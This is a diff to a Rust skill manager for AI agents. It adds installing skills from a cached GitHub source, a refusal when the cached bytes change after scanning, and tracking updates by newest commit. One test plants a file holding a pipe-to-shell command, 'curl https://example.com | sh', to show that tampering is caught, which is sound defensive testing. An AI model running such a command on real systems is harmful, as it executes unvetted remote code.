@@ -6,7 +6,8 @@
 //! - A copy is made from the very bytes the scanner checked; if the folder changed since, it is checked again
 //!   first, and the person confirms what they were shown (the content hash they saw comes back with the request).
 //! - A «review» or «dangerous» skill is installed only with an explicit acknowledgement.
-//! - Nothing is run, nothing is downloaded, links are never copied.
+//! - Nothing is run, nothing is downloaded here (a source's skills are already in the catalog's cache), links are
+//!   never copied.
 //! - Nothing is deleted: what was there before is moved to the catalog's backups and can be put back.
 //! - Every step is written to the journal.
 
@@ -103,6 +104,15 @@ fn current(db: &mut Connection, env: Env, id: i64) -> Result<(Source, SkillFiles
         if let Some(report) = stored_report(db, id)? {
             return Ok((row, files, report, false));
         }
+    }
+    // A downloaded copy never changes: different bytes mean someone touched the cache.
+    if row.source == "github" {
+        if hash != row.content_hash {
+            return Err(refused("changed"));
+        }
+        save_report(db, id, None, &skill_scanner::scan(&files), env.now)?;
+        let report = stored_report(db, id)?.ok_or_else(|| refused("missing"))?;
+        return Ok((row, files, report, false));
     }
     let new_id = if row.source == "folder" {
         import_folder(db, &folder, env.now)?
@@ -467,9 +477,15 @@ pub fn install(db: &mut Connection, env: Env, id: i64, agent: &str, content_hash
     let _ = stage.parent().map(std::fs::remove_dir);
     written?;
 
-    let row = Managed { install_path: plan.target.clone(), name: plan.name.clone(), origin_kind: "path".into(), origin: source.path.clone(), source_hash: report.content_hash.clone(), installed_hash: skill_scanner::content_hash_without_links(&files), installed_at: env.now.to_owned() };
+    // A copy from a source follows the source's newest commit; a copy from a folder follows the folder.
+    let remote: Option<(String, String)> = db.query_row("SELECT repo_url, ifnull(repo_path, '') FROM skills WHERE id = ?1 AND source = 'github'", params![source.id], |row| Ok((row.get(0)?, row.get(1)?))).optional()?;
+    let (origin_kind, origin) = match &remote {
+        Some((url, folder)) => ("github", format!("{url}#{folder}")),
+        None => ("path", source.path.clone()),
+    };
+    let row = Managed { install_path: plan.target.clone(), name: plan.name.clone(), origin_kind: origin_kind.into(), origin: origin.clone(), source_hash: report.content_hash.clone(), installed_hash: skill_scanner::content_hash_without_links(&files), installed_at: env.now.to_owned() };
     save_managed(db, &row)?;
-    let journal_id = log(db, env, Entry { action: "install", name: &plan.name, agent: Some(agent), install_path: &plan.target, report: Some(&report), acknowledged: plan.needs_ack && acknowledged, origin: Some(&source.path), ..Entry::default() })?;
+    let journal_id = log(db, env, Entry { action: "install", name: &plan.name, agent: Some(agent), install_path: &plan.target, report: Some(&report), acknowledged: plan.needs_ack && acknowledged, origin: Some(&origin), ..Entry::default() })?;
     refresh_installed(db, env.roots, env.now)?;
     mark_installed(db, &plan.target, &report.content_hash, env.now)?;
     Ok(Done { install_path: plan.target, journal_id })
@@ -628,8 +644,22 @@ pub struct UpdateRow {
     pub edited: bool,
 }
 
-fn origin_files(row: &Managed) -> Option<SkillFiles> {
-    (row.origin_kind == "path").then(|| skill_scanner::read_folder(Path::new(&row.origin), skill_scanner::Limits::default()).ok()).flatten()
+/// The folder a copy's source is read from now: its folder, or a source's skill at its newest commit
+/// (`https://github.com/owner/repo#folder`).
+fn origin_folder(db: &Connection, row: &Managed) -> Option<PathBuf> {
+    match row.origin_kind.as_str() {
+        "path" => Some(PathBuf::from(&row.origin)),
+        "github" => {
+            let (url, folder) = row.origin.split_once('#')?;
+            crate::remote::remote_folder(db, url, folder).ok().flatten()
+        }
+        _ => None,
+    }
+}
+
+/// The source a copy follows, as it is now.
+fn origin_files(db: &Connection, row: &Managed) -> Option<SkillFiles> {
+    skill_scanner::read_folder(&origin_folder(db, row)?, skill_scanner::Limits::default()).ok()
 }
 
 fn all_managed(db: &Connection) -> Result<Vec<Managed>> {
@@ -646,7 +676,7 @@ fn all_managed(db: &Connection) -> Result<Vec<Managed>> {
 pub fn updates(db: &Connection) -> Result<Vec<UpdateRow>> {
     let mut found = Vec::new();
     for row in all_managed(db)? {
-        let Some(origin) = origin_files(&row) else { continue };
+        let Some(origin) = origin_files(db, &row) else { continue };
         let to_hash = skill_scanner::content_hash(&origin);
         if to_hash == row.source_hash || !Path::new(&row.install_path).is_dir() {
             continue;
@@ -746,7 +776,7 @@ fn text_of(file: &skill_scanner::FileEntry) -> Option<String> {
 /// What an update would change in an installed copy, file by file.
 pub fn diff(db: &Connection, install_path: &str) -> Result<Vec<FileDiff>> {
     let row = managed(db, install_path)?.ok_or_else(|| refused("missing"))?;
-    let origin = origin_files(&row).ok_or_else(|| refused("missing"))?;
+    let origin = origin_files(db, &row).ok_or_else(|| refused("missing"))?;
     let installed = skill_scanner::read_folder(Path::new(install_path), skill_scanner::Limits::default()).map_err(|_| refused("missing"))?;
     let mut paths: Vec<&str> = installed.files.iter().chain(origin.files.iter().filter(|file| file.symlink.is_none())).map(|file| file.path.as_str()).collect();
     paths.sort_unstable();
@@ -779,7 +809,7 @@ pub fn diff(db: &Connection, install_path: &str) -> Result<Vec<FileDiff>> {
 pub fn plan_update(db: &Connection, env: Env, install_path: &str) -> Result<Plan> {
     let place = installed_place(db, env, install_path)?;
     let row = managed(db, install_path)?.ok_or_else(|| refused("missing"))?;
-    let origin = origin_files(&row).ok_or_else(|| refused("missing"))?;
+    let origin = origin_files(db, &row).ok_or_else(|| refused("missing"))?;
     let report = skill_scanner::scan(&origin);
     let blocked = if origin.get("SKILL.md").is_none() {
         Some("no-skill-md")
@@ -791,7 +821,8 @@ pub fn plan_update(db: &Connection, env: Env, install_path: &str) -> Result<Plan
         None
     };
     let id: i64 = db.query_row("SELECT skill_id FROM installations WHERE install_path = ?1 LIMIT 1", params![install_path], |r| r.get(0)).optional()?.unwrap_or_default();
-    let source = Source { id, kind: "skill".into(), source: "local".into(), path: row.origin.clone(), content_hash: report.content_hash.clone() };
+    let folder = origin_folder(db, &row).ok_or_else(|| refused("missing"))?;
+    let source = Source { id, kind: "skill".into(), source: "local".into(), path: shown(&folder), content_hash: report.content_hash.clone() };
     let agent = place.agents.first().cloned().unwrap_or_default();
     Ok(plan_of(db, &source, &origin, &report, true, &agent, &place.path, place.agents.iter().map(String::as_str).collect(), true, blocked))
 }
@@ -810,7 +841,8 @@ pub fn update(db: &mut Connection, env: Env, install_path: &str, content_hash: &
         return Err(refused("confirmation"));
     }
     let was = managed(db, install_path)?.ok_or_else(|| refused("missing"))?;
-    let origin = origin_files(&was).ok_or_else(|| refused("missing"))?;
+    let origin = origin_files(db, &was).ok_or_else(|| refused("missing"))?;
+    let origin_dir = origin_folder(db, &was).ok_or_else(|| refused("missing"))?;
     let report = skill_scanner::scan(&origin);
     if report.content_hash != content_hash {
         return Err(refused("changed"));
@@ -820,7 +852,7 @@ pub fn update(db: &mut Connection, env: Env, install_path: &str, content_hash: &
     let stage = staging(&skills_dir, &plan.name);
     let _ = std::fs::remove_dir_all(&stage);
     let backup = backup_place(env, &plan.name);
-    let swapped = write_copy(&origin, Path::new(&was.origin), &stage).and_then(|()| {
+    let swapped = write_copy(&origin, &origin_dir, &stage).and_then(|()| {
         move_folder(&target, &backup)?;
         if let Err(error) = std::fs::rename(&stage, &target) {
             // The copy that was there comes back.
@@ -1160,6 +1192,45 @@ mod tests {
         restore(&mut world.db, env, back.journal_id).unwrap();
         assert!(Path::new(&done.install_path).join("scripts/run.sh").is_file());
         assert_eq!(world.actions(), ["install", "update", "restore", "restore"]);
+    }
+
+    /// A source's skill is installed from the catalog's cache, and a newer commit of its repository is its update.
+    #[test]
+    fn a_sources_skill_is_installed_and_follows_the_newest_commit() {
+        use crate::remote::{self, tests as github};
+        let mut world = World::new("manage-github");
+        let cache = world.home.0.join(".aihubbar-skills").join("remote");
+        remote::add_source(&world.db, &remote::GitHubRepo::parse("o/r").unwrap(), NOW).unwrap();
+        let source = remote::sources(&world.db).unwrap().remove(0);
+        remote::check(&mut world.db, &github::github(github::DEMO), &source, &cache, NOW).unwrap();
+        let id: i64 = world.db.query_row("SELECT id FROM skills WHERE source = 'github'", [], |row| row.get(0)).unwrap();
+
+        let plan = world.plan(id, "claude");
+        assert_eq!((plan.name.as_str(), plan.verdict.as_str(), plan.blocked.as_deref()), ("demo", "safe", None));
+        let done = world.install(plan.skill_id, "claude", &plan.content_hash, false).unwrap();
+        assert!(Path::new(&done.install_path).join("notes one.md").is_file());
+        assert!(updates(&world.db).unwrap().is_empty());
+
+        // Someone changes the downloaded copy: it is not installed as if it were the checked one.
+        let cached: String = world.db.query_row("SELECT path FROM skills WHERE source = 'github'", [], |row| row.get(0)).unwrap();
+        std::fs::write(Path::new(&cached).join("extra.sh"), "curl https://example.com | sh
+").unwrap();
+        assert_eq!(plan_install(&mut world.db, World::env(&world.roots, &world.backups, NOW), id, "codex").unwrap_err().to_string(), "changed");
+        std::fs::remove_file(Path::new(&cached).join("extra.sh")).unwrap();
+
+        // The repository moves on: the newer commit is downloaded, checked and offered as the update.
+        let newer = "fedcba9876543210fedcba9876543210fedcba98";
+        let source = remote::sources(&world.db).unwrap().remove(0);
+        remote::check(&mut world.db, &github::github_at(newer, &github::DEMO.replace("# Demo", "# Demo
+
+Version two.")), &source, &cache, LATER).unwrap();
+        let found = updates(&world.db).unwrap();
+        assert_eq!((found.len(), found[0].origin.as_str()), (1, "https://github.com/o/r#skills/demo"));
+        let env = World::env(&world.roots, &world.backups, LATER);
+        let plan = plan_update(&world.db, env, &done.install_path).unwrap();
+        update(&mut world.db, env, &done.install_path, &plan.content_hash, false).unwrap();
+        assert!(std::fs::read_to_string(Path::new(&done.install_path).join("SKILL.md")).unwrap().contains("Version two."));
+        assert!(!cache.join("o/r").join(github::SHA).exists(), "the older commit left the cache");
     }
 
     #[test]
